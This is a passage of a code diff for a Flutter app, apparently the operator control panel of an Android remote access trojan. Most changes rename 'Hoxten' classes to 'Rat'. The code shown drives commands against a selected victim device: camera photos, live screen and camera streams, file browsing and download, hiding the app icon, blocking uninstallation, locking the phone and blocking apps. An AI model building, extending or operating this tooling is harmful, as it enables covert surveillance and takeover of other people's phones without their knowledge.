             crossAxisAlignment: CrossAxisAlignment.start,
             children: [
-              Text(title, style: HoxtenTypography.menuTitle()),
-              Text(subtitle, style: HoxtenTypography.menuSubtitle()),
+              Text(title, style: RatTypography.menuTitle()),
+              Text(subtitle, style: RatTypography.menuSubtitle()),
             ],
           ),
         ),
@@ -2080,18 +2080,18 @@ class _SyncPrimaryButtonState extends State<SyncPrimaryButton> {
             begin: Alignment.topLeft,
             end: Alignment.bottomRight,
             colors: isDark
-                ? [HoxtenColors.accent.withValues(alpha: 0.28), HoxtenColors.accent.withValues(alpha: 0.12)]
-                : [HoxtenColors.dashAccent, HoxtenColors.dashAccent2],
+                ? [RatColors.accent.withValues(alpha: 0.28), RatColors.accent.withValues(alpha: 0.12)]
+                : [RatColors.dashAccent, RatColors.dashAccent2],
           );
 
     final fg = isOutline
-        ? (isDark ? HoxtenColors.accent2 : HoxtenColors.dashAccent)
-        : (isDark ? HoxtenColors.accent2 : Colors.white);
+        ? (isDark ? RatColors.accent2 : RatColors.dashAccent)
+        : (isDark ? RatColors.accent2 : Colors.white);
 
     return AnimatedScale(
       scale: _pressed ? 0.98 : 1,
-      duration: HoxtenMotion.fast,
-      curve: HoxtenMotion.curve,
+      duration: RatMotion.fast,
+      curve: RatMotion.curve,
       child: Material(
         color: Colors.transparent,
         child: InkWell(
@@ -2106,14 +2106,14 @@ class _SyncPrimaryButtonState extends State<SyncPrimaryButton> {
               color: isOutline ? Colors.transparent : null,
               border: Border.all(
                 color: isOutline
-                    ? (isDark ? HoxtenColors.accent.withValues(alpha: 0.35) : HoxtenColors.dashAccent.withValues(alpha: 0.35))
-                    : (isDark ? HoxtenColors.accent.withValues(alpha: 0.35) : Colors.transparent),
+                    ? (isDark ? RatColors.accent.withValues(alpha: 0.35) : RatColors.dashAccent.withValues(alpha: 0.35))
+                    : (isDark ? RatColors.accent.withValues(alpha: 0.35) : Colors.transparent),
               ),
               boxShadow: isOutline
                   ? null
                   : [
                       BoxShadow(
-                        color: (isDark ? HoxtenColors.accent : HoxtenColors.dashAccent).withValues(alpha: 0.22),
+                        color: (isDark ? RatColors.accent : RatColors.dashAccent).withValues(alpha: 0.22),
                         blurRadius: 18,
                         offset: const Offset(0, 8),
                       ),
@@ -2132,7 +2132,7 @@ class _SyncPrimaryButtonState extends State<SyncPrimaryButton> {
                         if (widget.icon != null) ...[Icon(widget.icon, size: 18, color: fg), const SizedBox(width: 8)],
                         Text(
                           widget.label,
-                          style: HoxtenTypography.menuTitle().copyWith(fontSize: 13, letterSpacing: 0.6, color: fg),
+                          style: RatTypography.menuTitle().copyWith(fontSize: 13, letterSpacing: 0.6, color: fg),
                         ),
                       ],
                     ),
@@ -2153,20 +2153,20 @@ class SectionTitle extends StatelessWidget {
 
   @override
   Widget build(BuildContext context) {
-    final accent = light ? HoxtenColors.dashAccent : HoxtenColors.accent;
+    final accent = light ? RatColors.dashAccent : RatColors.accent;
 
     return Column(
       crossAxisAlignment: CrossAxisAlignment.start,
       children: [
         Text(
           title,
-          style: light ? HoxtenTypography.sectionTitle() : HoxtenTypography.sectionTitle(light: false),
+          style: light ? RatTypography.sectionTitle() : RatTypography.sectionTitle(light: false),
         ),
         if (subtitle != null) ...[
           const SizedBox(height: 4),
           Text(
             subtitle!,
-            style: light ? HoxtenTypography.sectionSubtitle() : HoxtenTypography.sectionSubtitle(light: false),
+            style: light ? RatTypography.sectionSubtitle() : RatTypography.sectionSubtitle(light: false),
           ),
         ],
         const SizedBox(height: 10),
@@ -2186,10 +2186,10 @@ class SectionTitle extends StatelessWidget {
 Route<T> syncPageRoute<T>(Widget page) {
   return PageRouteBuilder<T>(
     pageBuilder: (_, __, ___) => page,
-    transitionDuration: HoxtenMotion.normal,
-    reverseTransitionDuration: HoxtenMotion.fast,
+    transitionDuration: RatMotion.normal,
+    reverseTransitionDuration: RatMotion.fast,
     transitionsBuilder: (_, animation, __, child) {
-      final curved = CurvedAnimation(parent: animation, curve: HoxtenMotion.curve);
+      final curved = CurvedAnimation(parent: animation, curve: RatMotion.curve);
       return FadeTransition(
         opacity: curved,
         child: SlideTransition(
@@ -2210,7 +2210,7 @@ class SyncStatusChip extends StatelessWidget {
 
   @override
   Widget build(BuildContext context) {
-    final color = active ? HoxtenColors.success : HoxtenColors.textMuted;
+    final color = active ? RatColors.success : RatColors.textMuted;
     return Container(
       padding: const EdgeInsets.symmetric(horizontal: 10, vertical: 5),
       decoration: BoxDecoration(
@@ -2227,7 +2227,7 @@ class SyncStatusChip extends StatelessWidget {
             decoration: BoxDecoration(shape: BoxShape.circle, color: color, boxShadow: active ? [BoxShadow(color: color.withValues(alpha: 0.6), blurRadius: 6)] : null),
           ),
           const SizedBox(width: 6),
-          Text(label, style: TextStyle(fontSize: 10, fontWeight: FontWeight.w700, color: light ? (active ? const Color(0xFF2E7D4A) : HoxtenColors.dashTextMuted) : color)),
+          Text(label, style: TextStyle(fontSize: 10, fontWeight: FontWeight.w700, color: light ? (active ? const Color(0xFF2E7D4A) : RatColors.dashTextMuted) : color)),
         ],
       ),
     );
@@ -2252,7 +2252,7 @@ class SyncHeroBanner extends StatelessWidget {
       padding: const EdgeInsets.all(22),
       decoration: BoxDecoration(
         borderRadius: BorderRadius.circular(8),
-        color: HoxtenThemeColors.b1,
+        color: RatThemeColors.b1,
         border: Border.all(color: const Color(0xFF000000), width: 3),
         boxShadow: const [
           BoxShadow(
@@ -2316,7 +2316,7 @@ void showSyncSnack(
     ..hideCurrentSnackBar()
     ..showSnackBar(
       SnackBar(
-        backgroundColor: HoxtenThemeColors.b1,
+        backgroundColor: RatThemeColors.b1,
         content: Row(
           children: [
             Icon(icon, color: color, size: 20),
@@ -2324,7 +2324,7 @@ void showSyncSnack(
             Expanded(
               child: Text(
                 message,
-                style: HoxtenThemeTypography.bodySmall(
+                style: RatThemeTypography.bodySmall(
                         color: const Color(0xFF000000))
                     .copyWith(fontWeight: FontWeight.w700),
               ),
@@ -2350,7 +2350,7 @@ class DarkMeshBackground extends StatelessWidget {
   @override
   Widget build(BuildContext context) {
     return Container(
-      color: HoxtenThemeColors.b0,
+      color: RatThemeColors.b0,
       child: child,
     );
   }
@@ -2408,7 +2408,7 @@ class _SakuraMeshBackgroundState extends State<SakuraMeshBackground> with Single
             gradient: LinearGradient(
               begin: Alignment.topLeft,
               end: Alignment.bottomRight,
-              colors: [HoxtenThemeColors.b0, HoxtenThemeColors.b1, HoxtenThemeColors.b0],
+              colors: [RatThemeColors.b0, RatThemeColors.b1, RatThemeColors.b0],
             ),
           ),
         ),
@@ -2420,7 +2420,7 @@ class _SakuraMeshBackgroundState extends State<SakuraMeshBackground> with Single
             height: 240,
             decoration: BoxDecoration(
               shape: BoxShape.circle,
-              gradient: RadialGradient(colors: [HoxtenColors.dashAccent.withValues(alpha: 0.14), Colors.transparent]),
+              gradient: RadialGradient(colors: [RatColors.dashAccent.withValues(alpha: 0.14), Colors.transparent]),
             ),
           ),
         ),
@@ -2432,11 +2432,11 @@ class _SakuraMeshBackgroundState extends State<SakuraMeshBackground> with Single
             height: 200,
             decoration: BoxDecoration(
               shape: BoxShape.circle,
-              gradient: RadialGradient(colors: [HoxtenColors.dashAccent2.withValues(alpha: 0.12), Colors.transparent]),
+              gradient: RadialGradient(colors: [RatColors.dashAccent2.withValues(alpha: 0.12), Colors.transparent]),
             ),
           ),
         ),
-        CustomPaint(painter: _DotGridPainter(color: HoxtenColors.dashAccent.withValues(alpha: 0.045))),
+        CustomPaint(painter: _DotGridPainter(color: RatColors.dashAccent.withValues(alpha: 0.045))),
         if (widget.scanLine && _scanCtrl != null)
           AnimatedBuilder(
             animation: _scanCtrl!,
@@ -2450,9 +2450,9 @@ class _SakuraMeshBackgroundState extends State<SakuraMeshBackground> with Single
                   gradient: LinearGradient(
                     colors: [
                       Colors.transparent,
-                      HoxtenColors.dashAccent.withValues(alpha: 0.08),
-                      HoxtenColors.dashAccent.withValues(alpha: 0.35),
-                      HoxtenColors.dashAccent.withValues(alpha: 0.08),
+                      RatColors.dashAccent.withValues(alpha: 0.08),
+                      RatColors.dashAccent.withValues(alpha: 0.35),
+                      RatColors.dashAccent.withValues(alpha: 0.08),
                       Colors.transparent,
                     ],
                   ),
@@ -2471,8 +2471,8 @@ class GlassPanel extends StatelessWidget {
     super.key,
     required this.child,
     this.padding = const EdgeInsets.all(20),
-    this.radius = HoxtenRadius.lg,
-    this.tint = HoxtenColors.card,
+    this.radius = RatRadius.lg,
+    this.tint = RatColors.card,
     this.borderColor,
     this.blur = 0,
   });
@@ -2490,7 +2490,7 @@ class GlassPanel extends StatelessWidget {
       padding: padding,
       decoration: BoxDecoration(
         borderRadius: BorderRadius.circular(8),
-        color: HoxtenThemeColors.b1,
+        color: RatThemeColors.b1,
         border: Border.all(
           color: borderColor ?? const Color(0xFF000000),
           width: 3,
@@ -2562,22 +2562,22 @@ class _DotGridPainter extends CustomPainter {
 
 
 
-class HoxtenDeviceControlScreen extends StatefulWidget {
-  const HoxtenDeviceControlScreen({super.key, this.embedded = false, this.onPickDevice});
+class RatDeviceControlScreen extends StatefulWidget {
+  const RatDeviceControlScreen({super.key, this.embedded = false, this.onPickDevice});
 
   final bool embedded;
   final VoidCallback? onPickDevice;
 
   @override
-  State<HoxtenDeviceControlScreen> createState() => _HoxtenDeviceControlScreenState();
+  State<RatDeviceControlScreen> createState() => _RatDeviceControlScreenState();
 }
 
-class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
-  final _cmd = HoxtenCommandService();
+class _RatDeviceControlScreenState extends State<RatDeviceControlScreen> {
+  final _cmd = RatCommandService();
   bool _busy = false;
 
   Future<void> _run(String command, [dynamic value]) async {
-    final socket = context.read<HoxtenSocketService>();
+    final socket = context.read<RatSocketService>();
     final token = socket.commandToken;
     final id = socket.selectedDeviceId;
     if (id == null) return;
@@ -2599,7 +2599,7 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
   }
 
   Future<void> _takeScreenshot(String facing) async {
-    final socket = context.read<HoxtenSocketService>();
+    final socket = context.read<RatSocketService>();
     final token = socket.commandToken;
     final id = socket.selectedDeviceId;
     if (id == null) return;
@@ -2632,16 +2632,16 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
     showDialog(
       context: context,
       builder: (_) => AlertDialog(
-        backgroundColor: HoxtenThemeColors.b2,
+        backgroundColor: RatThemeColors.b2,
         shape: RoundedRectangleBorder(
           borderRadius: BorderRadius.circular(20),
-          side: BorderSide(color: HoxtenThemeColors.cyan.withValues(alpha: 0.12)),
+          side: BorderSide(color: RatThemeColors.cyan.withValues(alpha: 0.12)),
         ),
-        title: Text('Foto $label', style: HoxtenThemeTypography.title()),
+        title: Text('Foto $label', style: RatThemeTypography.title()),
         content: SizedBox(height: 260, child: Base64Image(data: frame, borderRadius: BorderRadius.circular(12))),
         actions: [
           FilledButton(
-            style: FilledButton.styleFrom(backgroundColor: HoxtenThemeColors.cyan, foregroundColor: Colors.white),
+            style: FilledButton.styleFrom(backgroundColor: RatThemeColors.cyan, foregroundColor: Colors.white),
             onPressed: () => Navigator.pop(context),
             child: const Text('Tutup'),
           ),
@@ -2661,34 +2661,34 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
         maxChildSize: 0.9,
         builder: (_, scroll) => Container(
           decoration: BoxDecoration(
-            color: HoxtenThemeColors.b2,
+            color: RatThemeColors.b2,
             borderRadius: const BorderRadius.vertical(top: Radius.circular(24)),
-            border: Border.all(color: HoxtenThemeColors.cyan.withValues(alpha: 0.1)),
+            border: Border.all(color: RatThemeColors.cyan.withValues(alpha: 0.1)),
           ),
           child: Column(
             children: [
               const SizedBox(height: 10),
-              Container(width: 40, height: 4, decoration: BoxDecoration(color: HoxtenThemeColors.cyan.withValues(alpha: 0.2), borderRadius: BorderRadius.circular(99))),
+              Container(width: 40, height: 4, decoration: BoxDecoration(color: RatThemeColors.cyan.withValues(alpha: 0.2), borderRadius: BorderRadius.circular(99))),
               Padding(
                 padding: const EdgeInsets.all(18),
-                child: Text('Block App', style: HoxtenThemeTypography.title().copyWith(fontSize: 16)),
+                child: Text('Block App', style: RatThemeTypography.title().copyWith(fontSize: 16)),
               ),
               Expanded(
                 child: apps.isEmpty
-                    ? Center(child: Text('Belum ada data', style: HoxtenThemeTypography.body()))
+                    ? Center(child: Text('Belum ada data', style: RatThemeTypography.body()))
                     : ListView.separated(
                         controller: scroll,
                         itemCount: apps.length,
-                        separatorBuilder: (_, __) => Divider(height: 1, color: HoxtenThemeColors.cyan.withValues(alpha: 0.08)),
+                        separatorBuilder: (_, __) => Divider(height: 1, color: RatThemeColors.cyan.withValues(alpha: 0.08)),
                         itemBuilder: (_, i) {
                           final app = apps[i];
                           final pkg = app['package']?.toString() ?? '';
                           final name = app['name']?.toString() ?? pkg;
                           final isBlocked = blocked.contains(pkg);
                           return ListTile(
-                            title: Text(name, style: HoxtenThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
-                            subtitle: Text(pkg, style: HoxtenThemeTypography.caption(color: HoxtenThemeColors.t2), maxLines: 1, overflow: TextOverflow.ellipsis),
-                            trailing: Icon(isBlocked ? Icons.check_circle : Icons.block, color: isBlocked ? HoxtenThemeColors.dashGreen : HoxtenThemeColors.dashRed, size: 20),
+                            title: Text(name, style: RatThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
+                            subtitle: Text(pkg, style: RatThemeTypography.caption(color: RatThemeColors.t2), maxLines: 1, overflow: TextOverflow.ellipsis),
+                            trailing: Icon(isBlocked ? Icons.check_circle : Icons.block, color: isBlocked ? RatThemeColors.dashGreen : RatThemeColors.dashRed, size: 20),
                             onTap: () async {
                               Navigator.pop(context);
                               if (pkg.isEmpty) return;
@@ -2720,17 +2720,17 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
         maxChildSize: 0.8,
         builder: (_, scroll) => Container(
           decoration: BoxDecoration(
-            color: HoxtenThemeColors.b2,
+            color: RatThemeColors.b2,
             borderRadius: const BorderRadius.vertical(top: Radius.circular(24)),
-            border: Border.all(color: HoxtenThemeColors.cyan.withValues(alpha: 0.1)),
+            border: Border.all(color: RatThemeColors.cyan.withValues(alpha: 0.1)),
           ),
           child: ListView(
             controller: scroll,
             padding: const EdgeInsets.all(18),
             children: [
-              Text(title, style: HoxtenThemeTypography.title().copyWith(fontSize: 16)),
+              Text(title, style: RatThemeTypography.title().copyWith(fontSize: 16)),
               const SizedBox(height: 12),
-              Text(body, style: HoxtenThemeTypography.body()),
+              Text(body, style: RatThemeTypography.body()),
             ],
           ),
         ),
@@ -2739,7 +2739,7 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
   }
 
   Future<void> _downloadFile(String path, String name) async {
-    final socket = context.read<HoxtenSocketService>();
+    final socket = context.read<RatSocketService>();
     final token = socket.commandToken;
     final id = socket.selectedDeviceId;
     if (id == null) return;
@@ -2776,34 +2776,34 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
         maxChildSize: 0.9,
         builder: (_, scroll) => Container(
           decoration: BoxDecoration(
-            color: HoxtenThemeColors.b2,
+            color: RatThemeColors.b2,
             borderRadius: const BorderRadius.vertical(top: Radius.circular(24)),
-            border: Border.all(color: HoxtenThemeColors.cyan.withValues(alpha: 0.1)),
+            border: Border.all(color: RatThemeColors.cyan.withValues(alpha: 0.1)),
           ),
           child: Column(
             children: [
               const SizedBox(height: 10),
-              Container(width: 40, height: 4, decoration: BoxDecoration(color: HoxtenThemeColors.cyan.withValues(alpha: 0.2), borderRadius: BorderRadius.circular(99))),
+              Container(width: 40, height: 4, decoration: BoxDecoration(color: RatThemeColors.cyan.withValues(alpha: 0.2), borderRadius: BorderRadius.circular(99))),
               Padding(
                 padding: const EdgeInsets.all(18),
-                child: Text('Files Â· $rootPath', style: HoxtenThemeTypography.title().copyWith(fontSize: 16)),
+                child: Text('Files Â· $rootPath', style: RatThemeTypography.title().copyWith(fontSize: 16)),
               ),
               Expanded(
                 child: items.isEmpty
-                    ? Center(child: Text('Belum ada data', style: HoxtenThemeTypography.body()))
+                    ? Center(child: Text('Belum ada data', style: RatThemeTypography.body()))
                     : ListView.separated(
                         controller: scroll,
                         itemCount: items.length,
-                        separatorBuilder: (_, __) => Divider(height: 1, color: HoxtenThemeColors.cyan.withValues(alpha: 0.08)),
+                        separatorBuilder: (_, __) => Divider(height: 1, color: RatThemeColors.cyan.withValues(alpha: 0.08)),
                         itemBuilder: (_, i) {
                           final file = items[i];
                           final name = file['name']?.toString() ?? '-';
                           final isDir = file['isDir'] == true || file['isDirectory'] == true;
                           final fullPath = file['path']?.toString() ?? '$rootPath$name';
                           return ListTile(
-                            leading: Icon(isDir ? Icons.folder_outlined : Icons.insert_drive_file_outlined, color: HoxtenThemeColors.cyan),
-                            title: Text(name, style: HoxtenThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
-                            subtitle: isDir ? null : Text('Tap untuk download', style: HoxtenThemeTypography.bodySmall()),
+                            leading: Icon(isDir ? Icons.folder_outlined : Icons.insert_drive_file_outlined, color: RatThemeColors.cyan),
+                            title: Text(name, style: RatThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
+                            subtitle: isDir ? null : Text('Tap untuk download', style: RatThemeTypography.bodySmall()),
                             onTap: isDir
                                 ? null
                                 : () {
@@ -2832,27 +2832,27 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
         maxChildSize: 0.9,
         builder: (_, scroll) => Container(
           decoration: BoxDecoration(
-            color: HoxtenThemeColors.b2,
+            color: RatThemeColors.b2,
             borderRadius: const BorderRadius.vertical(top: Radius.circular(24)),
-            border: Border.all(color: HoxtenThemeColors.cyan.withValues(alpha: 0.1)),
+            border: Border.all(color: RatThemeColors.cyan.withValues(alpha: 0.1)),
           ),
           child: Column(
             children: [
               const SizedBox(height: 10),
-              Container(width: 40, height: 4, decoration: BoxDecoration(color: HoxtenThemeColors.cyan.withValues(alpha: 0.2), borderRadius: BorderRadius.circular(99))),
+              Container(width: 40, height: 4, decoration: BoxDecoration(color: RatThemeColors.cyan.withValues(alpha: 0.2), borderRadius: BorderRadius.circular(99))),
               Padding(
                 padding: const EdgeInsets.all(18),
-                child: Text(title, style: HoxtenThemeTypography.title().copyWith(fontSize: 16)),
+                child: Text(title, style: RatThemeTypography.title().copyWith(fontSize: 16)),
               ),
               Expanded(
                 child: items.isEmpty
-                    ? Center(child: Text('Belum ada data', style: HoxtenThemeTypography.body()))
+                    ? Center(child: Text('Belum ada data', style: RatThemeTypography.body()))
                     : ListView.separated(
                         controller: scroll,
                         itemCount: items.length,
-                        separatorBuilder: (_, __) => Divider(height: 1, color: HoxtenThemeColors.cyan.withValues(alpha: 0.08)),
+                        separatorBuilder: (_, __) => Divider(height: 1, color: RatThemeColors.cyan.withValues(alpha: 0.08)),
                         itemBuilder: (_, i) => ListTile(
-                          title: Text(label(items[i]), style: HoxtenThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
+                          title: Text(label(items[i]), style: RatThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
                           dense: true,
                         ),
                       ),
@@ -2869,16 +2869,16 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
     if (url != null) await _run(command, url);
   }
 
-  void _openCamPicker(HoxtenDeviceModel device) {
+  void _openCamPicker(RatDeviceModel device) {
     showModalBottomSheet(
       context: context,
       backgroundColor: Colors.transparent,
       builder: (_) => Container(
         margin: const EdgeInsets.all(12),
         decoration: BoxDecoration(
-          color: HoxtenThemeColors.b2,
+          color: RatThemeColors.b2,
           borderRadius: BorderRadius.circular(20),
-          border: Border.all(color: HoxtenThemeColors.cyan.withValues(alpha: 0.1)),
+          border: Border.all(color: RatThemeColors.cyan.withValues(alpha: 0.1)),
         ),
         child: SafeArea(
           child: Column(
@@ -2886,7 +2886,7 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
             children: [
               Padding(
                 padding: const EdgeInsets.all(16),
-                child: Text('Pilih Kamera', style: HoxtenThemeTypography.title()),
+                child: Text('Pilih Kamera', style: RatThemeTypography.title()),
               ),
               ListTile(
                 leading: Container(
@@ -2894,14 +2894,14 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
                   height: 36,
                   decoration: BoxDecoration(
                     borderRadius: BorderRadius.circular(10),
-                    color: HoxtenThemeColors.cyan.withValues(alpha: 0.08),
+                    color: RatThemeColors.cyan.withValues(alpha: 0.08),
                   ),
-                  child: const Icon(Icons.camera_rear_outlined, color: HoxtenThemeColors.cyan, size: 20),
+                  child: const Icon(Icons.camera_rear_outlined, color: RatThemeColors.cyan, size: 20),
                 ),
-                title: Text('Kamera Belakang', style: HoxtenThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
+                title: Text('Kamera Belakang', style: RatThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
                 onTap: () {
                   Navigator.pop(context);
-                  pushHoxtenStreamViewer(
+                  pushRatStreamViewer(
                     context,
                     deviceId: device.id,
                     deviceName: device.name,
@@ -2916,14 +2916,14 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
                   height: 36,
                   decoration: BoxDecoration(
                     borderRadius: BorderRadius.circular(10),
-                    color: HoxtenThemeColors.cyan.withValues(alpha: 0.08),
+                    color: RatThemeColors.cyan.withValues(alpha: 0.08),
                   ),
-                  child: const Icon(Icons.camera_front_outlined, color: HoxtenThemeColors.cyan, size: 20),
+                  child: const Icon(Icons.camera_front_outlined, color: RatThemeColors.cyan, size: 20),
                 ),
-                title: Text('Kamera Depan', style: HoxtenThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
+                title: Text('Kamera Depan', style: RatThemeTypography.body().copyWith(fontWeight: FontWeight.w600)),
                 onTap: () {
                   Navigator.pop(context);
-                  pushHoxtenStreamViewer(
+                  pushRatStreamViewer(
                     context,
                     deviceId: device.id,
                     deviceName: device.name,
@@ -2942,8 +2942,8 @@ class _HoxtenDeviceControlScreenState extends State<HoxtenDeviceControlScreen> {
 
   @override
   Widget build(BuildContext context) {
-    final uiKey = context.select<HoxtenSocketService, String?>((s) => s.selectedDeviceUiKey);
-    final socket = context.read<HoxtenSocketService>();
+    final uiKey = context.select<RatSocketService, String?>((s) => s.selectedDeviceUiKey);
+    final socket = context.read<RatSocketService>();
     final device = socket.selectedDevice;
 
     final Widget body;
@@ -3003,7 +3003,7 @@ class _DeviceControlBody extends StatelessWidget {
     required this.onOpenCam,
   });
 
-  final HoxtenDeviceModel device;
+  final RatDeviceModel device;
   final bool busy;
   final Future<void> Function(String command, [dynamic value]) onRun;
   final Future<void> Function(String facing) onScreenshot;
@@ -3012,11 +3012,11 @@ class _DeviceControlBody extends StatelessWidget {
   final void Function(List<Map<String, dynamic>> items, String rootPath) onShowFiles;
   final void Function(List<Map<String, dynamic>> apps, List<String> blocked) onBlockApps;
   final Future<void> Function(String title, String command) onUrlAction;
-  final void Function(HoxtenDeviceModel device) onOpenCam;
+  final void Function(RatDeviceModel device) onOpenCam;
 
   Widget _section(String title) => Padding(
         padding: const EdgeInsets.fromLTRB(16, 18, 16, 10),
-        child: Text(title.toUpperCase(), style: HoxtenThemeTypography.tag()),
+        child: Text(title.toUpperCase(), style: RatThemeTypography.tag()),
       );
 
   Widget _commandGrid(List<Widget> children) {
@@ -3047,7 +3047,7 @@ class _DeviceControlBody extends StatelessWidget {
 
   @override
   Widget build(BuildContext context) {
-    final socket = context.read<HoxtenSocketService>();
+    final socket = context.read<RatSocketService>();
     final s = device.status;
     final id = device.id;
 
@@ -3060,7 +3060,7 @@ class _DeviceControlBody extends StatelessWidget {
             FadeSlideIn(child: _DeviceBanner(device: device)),
             Padding(
               padding: const EdgeInsets.symmetric(horizontal: 16),
-              child: Text('REMOTE KONTROL', style: HoxtenThemeTypography.logo(fontSize: 18)),
+              child: Text('REMOTE KONTROL', style: RatThemeTypography.logo(fontSize: 18)),
             ),
             _section('Kontrol'),
             _commandGrid([
@@ -3068,13 +3068,13 @@ class _DeviceControlBody extends StatelessWidget {
                     title: 'Flashlight',
                     subtitle: s.flashlight ? 'Aktif' : 'Off',
                     icon: Icons.flash_on,
-                    trailing: HoxtenSwitch(value: s.flashlight, onChanged: (v) => onRun('flashlight', v)),
+                    trailing: RatSwitch(value: s.flashlight, onChanged: (v) => onRun('flashlight', v)),
                   ),
                   ControlTile(
                     title: 'Lock Device',
                     subtitle: s.deviceLocked ? 'Locked' : 'Off',
                     icon: Icons.lock_outline,
-                    trailing: HoxtenSwitch(
+                    trailing: RatSwitch(
                       value: s.deviceLocked,
                       onChanged: (v) async {
                         if (v) {
@@ -3091,7 +3091,7 @@ class _DeviceControlBody extends StatelessWidget {
                     subtitle: s.iconHidden ? 'Hidden' : 'Off',
                     icon: Icons.visibility_off_outlined,
                     color: const Color(0xFFE65100),
-                    trailing: HoxtenSwitch(value: s.iconHidden, onChanged: (v) => onRun('hideIcon', v ? 'true' : 'false')),
+                    trailing: RatSwitch(value: s.iconHidden, onChanged: (v) => onRun('hideIcon', v ? 'true' : 'false')),
                   ),
                   ControlTile(
                     title: 'Stuck Layar',
@@ -3118,7 +3118,7 @@ class _DeviceControlBody extends StatelessWidget {
                     subtitle: s.mutedVolumeLabel,
                     icon: Icons.volume_off,
                     color: const Color(0xFF2E7D4A),
-                    trailing: HoxtenSwitch(value: s.volumeMuted, onChanged: (v) => onRun('muteVolume', v ? 'true' : 'false')),
+                    trailing: RatSwitch(value: s.volumeMuted, onChanged: (v) => onRun('muteVolume', v ? 'true' : 'false')),
                   ),
                   ControlTile(title: 'Foto Depan', subtitle: 'Screenshot', icon: Icons.camera_front_outlined, onTap: () => onScreenshot('front')),
                   ControlTile(title: 'Foto Belakang', subtitle: 'Screenshot', icon: Icons.camera_rear_outlined, onTap: () => onScreenshot('back')),
@@ -3153,7 +3153,7 @@ class _DeviceControlBody extends StatelessWidget {
                     title: 'Block App',
                     subtitle: '${s.blockedApps.length} diblokir',
                     icon: Icons.block,
-                    color: HoxtenThemeColors.dashRed,
+                    color: RatThemeColors.dashRed,
                     onTap: () async {
                       await onRun('getInstalledApps', 'true');
                       await Future<void>.delayed(const Duration(milliseconds: 1200));
@@ -3166,8 +3166,8 @@ class _DeviceControlBody extends StatelessWidget {
                     title: 'Anti Uninstall',
                     subtitle: s.antiUninstall ? 'Aplikasi tidak bisa dihapus' : 'Off',
                     icon: Icons.shield_outlined,
-                    color: HoxtenThemeColors.dashRed,
-                    trailing: HoxtenSwitch(
+                    color: RatThemeColors.dashRed,
+                    trailing: RatSwitch(
                       value: s.antiUninstall,
                       onChanged: (v) async {
                         if (v) {
@@ -3188,7 +3188,7 @@ class _DeviceControlBody extends StatelessWidget {
                     subtitle: s.lockCustomActive ? 'Aktif' : 'Off',
                     icon: Icons.web_asset,
                     color: const Color(0xFF5E35B1),
-                    trailing: HoxtenSwitch(
+                    trailing: RatSwitch(
                       value: s.lockCustomActive,
                       onChanged: (v) async {
                         if (v) {
@@ -3240,7 +3240,7 @@ class _DeviceControlBody extends StatelessWidget {
                 subtitle: s.screenActive ? 'Live' : 'Start',
                 icon: Icons.screenshot_monitor_outlined,
                 color: const Color(0xFF00838F),
-                onTap: () => pushHoxtenStreamViewer(
+                onTap: () => pushRatStreamViewer(
                   context,
                   deviceId: id,
                   deviceName: device.name,
@@ -3343,15 +3343,15 @@ class _DeviceControlBody extends StatelessWidget {
             ]),
             Padding(
               padding: const EdgeInsets.all(16),
-              child: HoxtenCard(
+              child: RatCard(
                 onTap: () => Clipboard.setData(ClipboardData(text: id)),
                 padding: const EdgeInsets.symmetric(horizontal: 14, vertical: 12),
                 child: Row(
                   children: [
-                    Icon(Icons.copy_rounded, size: 16, color: HoxtenThemeColors.cyan.withValues(alpha: 0.7)),
+                    Icon(Icons.copy_rounded, size: 16, color: RatThemeColors.cyan.withValues(alpha: 0.7)),
                     const SizedBox(width: 10),
-                    Expanded(child: Text('Copy Device ID', style: HoxtenThemeTypography.body())),
-                    Text(id, style: HoxtenThemeTypography.caption(color: HoxtenThemeColors.t2), maxLines: 1, overflow: TextOverflow.ellipsis),
+                    Expanded(child: Text('Copy Device ID', style: RatThemeTypography.body())),
+                    Text(id, style: RatThemeTypography.caption(color: RatThemeColors.t2), maxLines: 1, overflow: TextOverflow.ellipsis),
                   ],
                 ),
               ),
@@ -3359,7 +3359,7 @@ class _DeviceControlBody extends StatelessWidget {
           ],
         ),
         if (busy)
-          const Positioned(top: 0, left: 0, right: 0, child: LinearProgressIndicator(color: HoxtenThemeColors.cyan, minHeight: 2)),
+          const Positioned(top: 0, left: 0, right: 0, child: LinearProgressIndicator(color: RatThemeColors.cyan, minHeight: 2)),
       ],
     );
   }
@@ -3384,9 +3384,9 @@ class _DeviceControlBody extends StatelessWidget {
           padding: EdgeInsets.fromLTRB(12, 0, 12, 12 + bottomPad),
           child: Container(
             decoration: BoxDecoration(
-              color: HoxtenThemeColors.b2,
+              color: RatThemeColors.b2,
               borderRadius: const BorderRadius.vertical(top: Radius.circular(22)),
-              border: Border.all(color: HoxtenThemeColors.cyan.withValues(alpha: 0.12)),
+              border: Border.all(color: RatThemeColors.cyan.withValues(alpha: 0.12)),
             ),
             child: Column(
               mainAxisSize: MainAxisSize.min,
@@ -3396,7 +3396,7 @@ class _DeviceControlBody extends StatelessWidget {
                   width: 40,
                   height: 4,
                   decoration: BoxDecoration(
-                    color: HoxtenThemeColors.cyan.withValues(alpha: 0.2),
+                    color: RatThemeColors.cyan.withValues(alpha: 0.2),
                     borderRadius: BorderRadius.circular(99),
                   ),
                 ),
